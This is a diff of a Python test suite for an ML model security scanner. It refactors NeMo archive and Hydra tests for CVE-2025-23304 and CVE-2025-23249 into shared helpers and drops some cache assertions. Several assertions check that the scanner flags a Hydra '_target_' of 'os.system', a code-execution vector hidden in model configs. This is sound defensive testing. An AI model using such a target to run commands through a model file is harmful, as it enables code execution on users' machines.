         monkeypatch.setattr(tar_scanner_module.TarScanner, "_preflight_tar_archive", truncate_after_preflight)
 
         cache_dir = tmp_path / "identity-corruption-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            aggregate = scan_model_directory_or_file(
-                str(nemo_path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
-
+        with _scan_without_cache_entry(nemo_path, cache_dir) as aggregate:
             metadata = aggregate.file_metadata[str(nemo_path)]
             integrity_issues = [
                 issue
@@ -6220,7 +5835,6 @@ class TestCVE202523304HydraTarget:
             assert len(integrity_issues) == 1
             assert integrity_issues[0].severity == IssueSeverity.INFO
             assert determine_exit_code(aggregate) == 2
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_identity_caused_nemo_integrity_failure_preserves_prior_finding(
         self,
@@ -6243,14 +5857,7 @@ class TestCVE202523304HydraTarget:
         monkeypatch.setattr(NemoScanner, "_scan_nemo_archive", fail_after_nemo_finding)
 
         cache_dir = tmp_path / "identity-corruption-finding-cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            aggregate = scan_model_directory_or_file(
-                str(nemo_path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-            )
-
+        with _scan_without_cache_entry(nemo_path, cache_dir) as aggregate:
             integrity_issues = [
                 issue
                 for issue in aggregate.issues
@@ -6260,7 +5867,6 @@ class TestCVE202523304HydraTarget:
             assert len(integrity_issues) == 1
             assert integrity_issues[0].severity == IssueSeverity.INFO
             assert determine_exit_code(aggregate) == 1
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_nemo_preflight_interrupt_closes_bound_descriptor(
         self,
@@ -6339,11 +5945,7 @@ class TestCVE202523304HydraTarget:
             cache_scan_results=False,
         )
 
-        aggregate_checks = [
-            check
-            for check in direct_result.checks
-            if check.name == "TAR Aggregate Size Limit Check" and check.status == CheckStatus.FAILED
-        ]
+        aggregate_checks = _failed_checks(direct_result, "TAR Aggregate Size Limit Check")
         assert direct_result.scanner_name == "nemo"
         assert direct_result.success is False
         assert aggregate_checks
@@ -6354,18 +5956,10 @@ class TestCVE202523304HydraTarget:
         assert determine_exit_code(aggregate_result) == 1
 
         cache_dir = tmp_path / "cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            cached_aggregate = scan_model_directory_or_file(
-                str(nemo_path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-                max_tar_total_uncompressed_size=15_000,
-                max_total_size=15_000,
-            )
-
+        with _scan_without_cache_entry(
+            nemo_path, cache_dir, max_tar_total_uncompressed_size=15_000, max_total_size=15_000
+        ) as cached_aggregate:
             assert cached_aggregate.success is False
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_declared_nemo_aggregate_budget_exhaustion_stops_later_nested_work(
         self,
@@ -6398,11 +5992,7 @@ class TestCVE202523304HydraTarget:
             },
         )
 
-        aggregate_checks = [
-            check
-            for check in result.checks
-            if check.name == "TAR Aggregate Size Limit Check" and check.status == CheckStatus.FAILED
-        ]
+        aggregate_checks = _failed_checks(result, "TAR Aggregate Size Limit Check")
         assert result.scanner_name == "nemo"
         assert result.success is False
         assert result.metadata["analysis_incomplete"] is True
@@ -6427,18 +6017,11 @@ class TestCVE202523304HydraTarget:
         assert determine_exit_code(aggregate_result) == 1
 
         cache_dir = tmp_path / "cache"
-        with IsolatedCacheManager(reset_cache_manager):
-            cached_aggregate = scan_model_directory_or_file(
-                str(nemo_path),
-                cache_enabled=True,
-                cache_dir=str(cache_dir),
-                min_cache_file_size=0,
-                max_tar_total_uncompressed_size=15_000,
-            )
-
+        with _scan_without_cache_entry(
+            nemo_path, cache_dir, max_tar_total_uncompressed_size=15_000
+        ) as cached_aggregate:
             assert cached_aggregate.success is False
             assert determine_exit_code(cached_aggregate) == 1
-            assert get_cache_manager(str(cache_dir), enabled=True).get_stats()["total_entries"] == 0
 
     def test_declared_nemo_reference_budget_exhaustion_stops_later_references(
         self,
@@ -6467,11 +6050,7 @@ class TestCVE202523304HydraTarget:
             },
         )
 
-        aggregate_checks = [
-            check
-            for check in result.checks
-            if check.name == "TAR Aggregate Size Limit Check" and check.status == CheckStatus.FAILED
-        ]
+        aggregate_checks = _failed_checks(result, "TAR Aggregate Size Limit Check")
         assert result.success is False
         assert result.metadata["analysis_incomplete"] is True
         assert result.metadata["scan_outcome"] == INCONCLUSIVE_SCAN_OUTCOME
@@ -6510,11 +6089,7 @@ class TestCVE202523304HydraTarget:
         assert result.metadata.get("analysis_incomplete") is not True
         assert "scan_outcome" not in result.metadata
         assert not result.metadata.get("scan_outcome_reasons")
-        assert not [
-            check
-            for check in result.checks
-            if check.name == "TAR Aggregate Size Limit Check" and check.status == CheckStatus.FAILED
-        ]
+        assert not _failed_checks(result, "TAR Aggregate Size Limit Check")
 
 
 def _scan_hydra_targets(tmp_path: Path, targets: list[str]) -> list[Check]:
@@ -6539,13 +6114,33 @@ def _assert_hydra_targets_critical(tmp_path: Path, targets: list[str]) -> None:
         assert check.details["cve_id"] == "CVE-2025-23304", target
 
 
+def _assert_nemo_link_incomplete(path: Path) -> ScanResult:
+    result = scan_file(str(path), config={"cache_scan_results": False})
+
+    assert result.scanner_name == "nemo"
+    assert result.success is False
+    assert "nemo_link_semantics_incomplete" in result.metadata["scan_outcome_reasons"]
+    return result
+
+
+def _assert_critical_handler_finding(result: ScanResult) -> None:
+    assert any(
+        "Handler contains high-risk execution primitives" in check.message
+        and check.status == CheckStatus.FAILED
+        and check.severity == IssueSeverity.CRITICAL
+        for check in result.checks
+    )
+
+
 def _assert_nemo_reports_os_system_target(result: ScanResult) -> None:
     assert result.scanner_name == "nemo"
+    _assert_os_system_target(result)
+
+
+def _assert_os_system_target(result: ScanResult) -> None:
     assert any(
-        check.name == "CVE-2025-23304: Dangerous Hydra _target_"
-        and check.status == CheckStatus.FAILED
-        and check.details["target"] == "os.system"
-        for check in result.checks
+        check.details["target"] == "os.system"
+        for check in _failed_checks(result, "CVE-2025-23304: Dangerous Hydra _target_")
     )
 
 
@@ -6578,10 +6173,9 @@ def _assert_nemo_torch7_checkpoint_cve(tmp_path: Path, filename: str, payload: b
 
     result = NemoScanner().scan(str(nemo_path))
 
-    cve_checks = [check for check in result.checks if check.details.get("cve_id") == "CVE-2025-23249"]
-    assert len(cve_checks) == 1
-    assert cve_checks[0].severity == IssueSeverity.CRITICAL
-    assert cve_checks[0].details["nested_scanner"] == "torch7"
+    cve_check = _single_checkpoint_cve_check(result)
+    assert cve_check.severity == IssueSeverity.CRITICAL
+    assert cve_check.details["nested_scanner"] == "torch7"
 
 
 def _assert_core_routes_renamed_nemo(
